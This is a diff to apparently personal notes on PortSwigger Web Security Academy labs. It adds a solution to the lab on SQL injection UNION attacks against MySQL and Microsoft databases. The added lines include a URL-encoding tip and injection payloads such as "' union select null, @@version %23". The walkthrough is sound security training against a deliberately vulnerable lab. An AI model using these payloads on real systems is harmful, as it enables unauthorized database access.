@@ -140,13 +140,21 @@ To solve the lab, perform a [SQL injection UNION](https://portswigger.net/web-se
 <details>
 <summary>
 
-### Practitioner [lab]():<br>
+### Practitioner [lab](https://portswigger.net/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft):<br>SQL injection attack, querying the database type and version on MySQL and Microsoft
 
 </summary>
 
 - Solution
     
-    1. Take care how `#` might get represented! url encoded it!
+    1. Take care how `#` might get represented! url encoded it! Also for `<space>`
+        ```sh
+        echo -n '#' | jq -sRr @uri
+        ```
+    2. Check number of columns with `' union select null,.. %23`
+    3. Get version.
+        ```sql
+        ' union select null, @@version %23
+        ```
 
 </details>
 
